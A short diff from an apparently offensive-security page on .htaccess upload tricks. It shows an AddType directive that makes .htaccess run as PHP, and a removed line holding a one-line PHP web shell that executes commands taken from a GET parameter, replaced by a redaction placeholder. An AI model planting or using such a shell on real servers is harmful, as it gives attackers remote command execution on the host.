@@ -34,7 +34,7 @@ AddType application/x-httpd-php .htaccess
 
 ```php
 ###### SHELL ######
-<?php echo "\n";passthru($_GET['c']." 2>&1"); ?>
+[PHP_EXEC_SNIPPET_REDACTED]
 ```
 
 ## Polyglot .htaccess
